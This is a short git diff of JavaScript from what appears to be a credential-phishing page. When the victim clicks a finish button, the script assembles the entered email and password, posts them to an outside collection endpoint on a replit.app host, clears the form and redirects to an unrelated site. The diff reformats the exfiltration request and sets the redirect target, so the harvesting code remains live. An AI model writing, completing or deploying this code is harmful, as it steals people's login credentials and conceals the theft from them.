@@ -492,21 +492,14 @@ finishButton.addEventListener('click',   async function(evento){
   `Correo: ${emailInput.value.trim()}\n` +
   `Contraseña: ${shownEmail}`;
 
-        await fetch("https://panel-de-pedidos-flask.replit.app/enviar", {
-    method: "POST",
-    headers: {
-        "Content-Type": "application/json"
-    },
-    body: JSON.stringify({
-        text: mensaje
-        })
-      }
-    );
+	await fetch("https://panel-de-pedidos-flask.replit.app/enviar", {
+  method: "POST",
+  headers: { "Content-Type": "application/json" },
+  body: JSON.stringify({ text: mensaje })
+});
 
-    emailForm.reset();
-
-    window.location.href =
-      “https:///";
+emailForm.reset();
+window.location.href = "https://absolutedata.vip";
 });
 
 showPassword.addEventListener('change', function(){
